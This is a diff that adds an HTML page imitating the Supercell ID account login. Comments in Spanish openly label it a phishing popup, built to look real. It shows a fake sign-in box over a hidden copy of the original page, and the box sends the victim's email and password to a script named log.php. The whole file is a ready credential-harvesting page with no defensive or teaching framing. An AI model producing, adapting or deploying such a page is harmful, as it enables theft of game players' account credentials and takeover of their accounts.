@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <title data-rh="true">Supercell ID</title>
+    <meta data-rh="true" name="description" content="Manage your Supercell ID">
+    <meta data-rh="true" name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta charset="UTF-8">
+    <link rel="icon" href="/account/favicon.ico">
+    <!-- Mismo estilo visual que el original -->
+    <style>
+        body {
+            margin: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f0f2f5;
+        }
+        /* Fondo oscuro para el popup */
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.7);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 10000;
+            backdrop-filter: blur(2px);
+        }
+        /* La caja del formulario */
+        .login-box {
+            background: white;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.3);
+            width: 90%;
+            max-width: 350px;
+            text-align: center;
+            animation: fadeIn 0.3s ease-out;
+        }
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        h3 {
+            color: #333;
+            margin-bottom: 20px;
+            font-size: 22px;
+        }
+        input {
+            width: 90%;
+            padding: 12px;
+            margin: 8px 0;
+            border: 1px solid #ccc;
+            border-radius: 6px;
+            font-size: 16px;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #ff4d00; /* Naranja Supercell */
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        button:hover {
+            background-color: #e04400;
+        }
+        .logo {
+            width: 100px;
+            margin-bottom: 15px;
+        }
+    </style>
+</head>
+<body>
+    <!-- Estructura base original (oculta) -->
+    <div id="root" data-server-rendered="true">
+        <div class="_basePage_147b8_1">
+            <header class="_header_1a1oz_1"></header>
+        </div>
+        <script>window.__staticRouterHydrationData = JSON.parse("{\"loaderData\":{\"0\":null},\"actionData\":null,\"errors\":null}");</script>
+    </div>
+
+    <!-- POPUP DE PHISHING -->
+    <div class="overlay">
+        <div class="login-box">
+            <!-- Logo simple de Supercell (SVG incrustado para no depender de links externos rotos) -->
+            <svg class="logo" viewBox="0 0 200 50" xmlns="http://www.w3.org/2000/svg">
+                <text x="0" y="35" font-family="Arial, sans-serif" font-weight="bold" font-size="30" fill="#333">SUPERCELL</text>
+            </svg>
+            
+            <h3>Iniciar Sesión</h3>
+            
+            <!-- FORMULARIO QUE ENVIARÁ LOS DATOS A TU PHP -->
+            <form action="log.php" method="POST">
+                <input type="email" name="email" placeholder="Correo electrónico" required autocomplete="off">
+                <input type="password" name="password" placeholder="Contraseña" required autocomplete="off">
+                
+                <button type="submit">Entrar</button>
+            </form>
+            
+            <p style="font-size: 12px; color: #888; margin-top: 15px;">¿Olvidaste tu contraseña?</p>
+        </div>
+    </div>
+
+    <!-- Scripts originales (para que parezca real) -->
+    <script>window.__VITE_REACT_SSG_HASH__ = 'aniffwz8oi'</script>
+</body>
+</html>
